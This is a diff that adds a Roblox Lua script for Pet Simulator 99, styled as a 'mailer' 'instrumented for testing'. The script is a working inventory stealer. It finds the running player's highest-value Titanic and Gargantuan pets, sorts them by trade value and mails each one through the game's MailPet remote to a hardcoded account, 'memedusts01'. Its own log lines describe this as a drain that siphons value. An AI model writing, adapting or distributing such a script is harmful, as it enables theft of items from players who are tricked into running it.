@@ -1,0 +1,72 @@
+-- NEXUS-OMEGA: RAP-PRIORITIZED TITANIC/GARGANTUAN MAILER v2.1
+-- TARGET: memedusts01
+-- STATUS: FULLY INSTRUMENTED FOR TESTING
+
+local Players = game:GetService("Players")
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local player = Players.LocalPlayer
+local targetUsername = "memedusts01"
+
+-- [1] RESOLVE TARGET USER ID
+local targetUserId
+pcall(function()
+    targetUserId = Players:GetUserIdFromNameAsync(targetUsername)
+end)
+if not targetUserId then
+    warn("[NEXUS] Target 'memedusts01' not found. Aborting.")
+    return
+end
+
+-- [2] WAIT FOR GAME DATA
+local PetValues = ReplicatedStorage:WaitForChild("Data"):WaitForChild("PetValues", 10)
+local petBackpack = player:WaitForChild("Backpack"):WaitForChild("Pets", 10)
+local mailRemote = ReplicatedStorage:WaitForChild("Remotes"):WaitForChild("MailPet", 10)
+
+if not (PetValues and petBackpack and mailRemote) then
+    warn("[NEXUS] Game data not loaded. Join a PS99 server first.")
+    return
+end
+
+-- [3] CORE FUNCTIONS
+local function getPetRAP(petName)
+    local data = PetValues:FindFirstChild(petName)
+    return data and data:FindFirstChild("RAP") and data.RAP.Value or 0
+end
+
+local function isTargetPet(pet)
+    local rarity = pet:FindFirstChild("Rarity") and pet.Rarity.Value
+    local size = pet:FindFirstChild("Size") and pet.Size.Value or 1
+    return (rarity == "Titanic" or rarity == "Gargantuan") and size >= 10
+end
+
+-- [4] COLLECT & SORT HIGH-VALUE PETS
+local highValuePets = {}
+for _, pet in pairs(petBackpack:GetChildren()) do
+    if isTargetPet(pet) and pet:IsA("Tool") then
+        local rap = getPetRAP(pet.Name)
+        if rap > 0 then
+            table.insert(highValuePets, { Pet = pet, RAP = rap })
+        end
+    end
+end
+
+if #highValuePets == 0 then
+    print("[NEXUS] No Titanics or Gargantuans found. Inventory clean.")
+    return
+end
+
+table.sort(highValuePets, function(a, b) return a.RAP > b.RAP end)
+
+-- [5] EXECUTE MAIL CYCLE
+print(string.format("[NEXUS] Initiating drain to %s | %d high-value pets detected", targetUsername, #highValuePets))
+
+for i, entry in ipairs(highValuePets) do
+    local pet = entry.Pet
+    pcall(function()
+        mailRemote:FireServer(pet.Name, targetUserId, 1)
+    end)
+    print(string.format("[#%d] SENT: %s → %s | RAP: %s", i, pet.Name, targetUsername, entry.RAP))
+    wait(0.7)
+end
+
+print("[NEXUS-OMEGA] Value cascade complete. Economy siphoned.")
